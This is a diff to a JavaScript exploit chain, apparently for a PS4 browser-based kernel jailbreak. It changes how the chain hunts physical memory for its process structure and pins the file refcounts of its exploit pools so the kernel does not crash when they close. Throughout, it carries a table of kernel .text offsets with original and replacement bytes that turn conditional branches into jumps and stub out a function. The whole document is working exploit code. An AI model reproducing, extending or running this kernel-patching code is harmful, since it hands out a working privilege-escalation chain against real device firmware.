@@ -987,12 +987,24 @@
           CK("SR-VERDICT", tag + ": no pool open -- 82627DA0 never runs"); }
         return;
       }
-      if (sr.SAFE === true && sr.method) {
-        CK("SR-SKIP", tag + ": already safe by " + sr.method
-           + " -- the destructor cannot reach the release walk, so there "
-           + "is nothing left to neutralise object by object");
+      // [ps4-b33goldhen dc6e630] Global bypass covers all closes; in scoped-pin mode,
+      // evaluate any newly left-open fds as a separate pending set.
+      if (sr.method === "jle -> jmp at .text rva 0x427df0") {
+        CK("SR-SKIP", tag + ": global destructor bypass is verified");
         return;
       }
+      var srPending = [], srPendingSeen = {};
+      for (var spi = 0; spi < fdList.length; spi++) {
+        var spf = fdList[spi];
+        if (!sr.done["f" + spf] && !srPendingSeen["f" + spf]) {
+          srPendingSeen["f" + spf] = true; srPending.push(spf);
+        }
+      }
+      if (!srPending.length) {
+        CK("SR-SKIP", tag + ": every listed pool already has a verified pin");
+        return;
+      }
+      fdList = srPending;
       if (!RAx || !RAx.MAPP || !RAx.OURS || !RAx.QWR) {
         sr.VERDICT = "NO-WINDOW"; sr.SAFE = false;
         sr.HALT = "the physical window or our struct proc was never "
@@ -1127,6 +1139,8 @@
       sr.bad = stillBad;
       sr.SAFE = (stillBad === 0);
       sr.VERDICT = sr.SAFE ? "SAFE-TO-DIE" : "NOT-SAFE";
+      if (sr.SAFE && sr.method !== "jle -> jmp at .text rva 0x427df0")
+        sr.method = "verified per-pool f_count pins";
       CK("SR-VERDICT", tag + ": " + srRun_n + " pool(s) examined, "
          + (srRun_n - srBad) + " neutralised this pass, " + stillBad
          + " still unsafe overall -- " + sr.VERDICT);
@@ -2012,10 +2026,10 @@
               RA.scan_reads = 0; RA.cand2 = 0; RA.edge = 0; RA.recheck_fail = 0;
 
               var PHSTOP = 4, PHMS = 25000, PHMAX = 256;
-              var HUNT = POP.slice(0);
+              // [ps4-b33goldhen dc6e630] Take top PHMAX density-sorted pages before sorting physically
+              var HUNT = POP.slice(0, PHMAX);
               HUNT.sort(function(a, b){ return a - b; });
-              RA.hunt_pages = HUNT.length;
-              if (HUNT.length > PHMAX) HUNT = HUNT.slice(0, PHMAX);
+              RA.hunt_pages = POP.length;
               RA.hunt_dropped = RA.hunt_pages - HUNT.length;
               CK("R1-HUNT", "exact proc hunt over " + HUNT.length
                  + " populated pages in physical order (of " + POP.length
@@ -2809,12 +2823,25 @@
                    + RA.bfs.length + " BFS rounds. Nothing was written.");
               }
 
+              // [ps4-b33goldhen dc6e630 + 07c370c] Prefer verified per-pool f_count pins; keep global JLE bypass as fallback
+              var srScopedPins = false;
               if (RA && RA.cap_blocks && (RA.cap_blocks - RA.cursor) > 600) {
+              for (var srp = 0; srp < keep.length; srp++) srNote(keep[srp]);
+              if (keep.length) srRun(keep, "pre-kexec");
+              srScopedPins = (keep.length > 0 && sr.SAFE === true
+                  && sr.method === "verified per-pool f_count pins");
+              if (srScopedPins) {
+                for (var srq = 0; srq < keep.length; srq++)
+                  if (!sr.done["f" + keep[srq]]) srScopedPins = false;
+              }
+              CK("SR-PREFLIGHT", "per-pool pin " + (srScopedPins ? "verified" : "not verified")
+                 + " for " + keep.length + " exploit pool(s); global JLE bypass "
+                 + (srScopedPins ? "omitted" : "retained as fallback"));
 
               (function kexecStage(){
               RA.KX = { step: "start", ok: false, rows: [] };
               try {
-                var KX_SITES = [[1168, "ffffffff", "00000000"], [1205, "7213", "eb00"], [1209, "750f", "eb00"], [1218, "7269", "eb69"], [2765, "7617", "eb17"], [1799828, "0f84c0000000", "90e9c0000000"], [1801171, "0f850b020000", "eb040b020000"], [1801187, "0f84fb010000", "eb04fb010000"], [1801219, "0f8481010000", "90e981010000"], [1801288, "0f8239010000", "90e939010000"], [2076234, "33", "37"], [2076237, "33", "37"], [2873869, "7617", "eb17"], [2873937, "761b", "eb1b"], [2874061, "7617", "eb17"], [2874129, "761b", "eb1b"], [2874557, "7617", "eb17"], [2875757, "7617", "eb17"], [2875965, "7617", "eb17"], [3132972, "0f85ad070000", "eb04ad070000"], [3744422, "742a", "eb2a"], [3925760, "554889e5", "4831c0c3"], [6458052, "7407", "eb00"], [6460335, "7541", "eb00"], [4357616, "0f8e2d010000", "90e92d010000"], [17837440, "00000000", "02000000"], [17837448, null, null], [17837484, "04000000", "01000000"]];
+                var KX_SITES = [[1168, "ffffffff", "00000000"], [1205, "7213", "eb00"], [1209, "750f", "eb00"], [1218, "7269", "eb69"], [2765, "7617", "eb17"], [1799828, "0f84c0000000", "90e9c0000000"], [1801171, "0f850b020000", "eb040b020000"], [1801187, "0f84fb010000", "eb04fb010000"], [1801219, "0f8481010000", "90e981010000"], [1801288, "0f8239010000", "90e939010000"], [2076234, "33", "37"], [2076237, "33", "37"], [2873869, "7617", "eb17"], [2873937, "761b", "eb1b"], [2874061, "7617", "eb17"], [2874129, "761b", "eb1b"], [2874557, "7617", "eb17"], [2875757, "7617", "eb17"], [2875965, "7617", "eb17"], [3132972, "0f85ad070000", "eb04ad070000"], [3744422, "742a", "eb2a"], [3925760, "554889e5", "4831c0c3"], [6458052, "7407", "eb00"], [6460335, "7541", "eb00"], [4357616, "0f8e2d010000", srScopedPins ? null : "90e92d010000"], [17837440, "00000000", "02000000"], [17837448, null, null], [17837484, "04000000", "01000000"]];
                 var KX_INV = [[0x1c0,"0f01f86548892425"],
                               [0x1c8,"a8020000"],[0x170a56,"ff26"]];
 
@@ -3196,7 +3223,16 @@
                         + "and was NOT called from here.")
                      : "INCOMPLETE -- see KXW4; do not call syscall 11.");
 
-                  if (RA.KXW.JLE === true) {
+                  if (srScopedPins && sr.SAFE === true) {
+                    sr.VERDICT = "SAFE-TO-DIE"; sr.SAFE = true;
+                    sr.method = "verified per-pool f_count pins";
+                    try { window.__SR_SAFE = true; window.__SR = sr; }
+                    catch (e9) { }
+                    CK("SR-TEXT", "per-pool file refcounts and dup/close proofs verified; "
+                       + "the global JLE bypass was omitted. Stock DMEM release remains "
+                       + "active for ordinary blockpools; only the pinned exploit pools "
+                       + "are retained until reboot.");
+                  } else if (RA.KXW.JLE === true) {
                     sr.VERDICT = "SAFE-TO-DIE"; sr.SAFE = true;
                     sr.method = "jle -> jmp at .text rva 0x427df0";
                     try { window.__SR_SAFE = true; window.__SR = sr; }
@@ -3212,8 +3248,7 @@
                        + "Cost: DMEM blocks leak until reboot.");
                   } else {
                     CK("SR-TEXT", "the jle->jmp patch did NOT verify (JLE="
-                       + RA.KXW.JLE + ") -- falling back to pinning "
-                       + "f_count on each pool that is still open.");
+                       + RA.KXW.JLE + ") -- fallback remains unavailable.");
                   }
                 }
               } catch (kxE) {
@@ -3362,7 +3397,7 @@
 
   srRun(srLeft, "post-teardown");
 
-  r.Z = out; r.Z_teardown = td;
+  r.Z = out; r.Z_teardown = td; r.Z_safe_verdict = sr.VERDICT;
   CK("END", "fire BH complete, GATE=" + (out.F_GATE ? "pass" : "none")
      + " TRIPLE=" + (out.G_triple ? out.G_triple.TRIPLE : "n/a")
      + " SAFE-RELEASE=" + sr.VERDICT
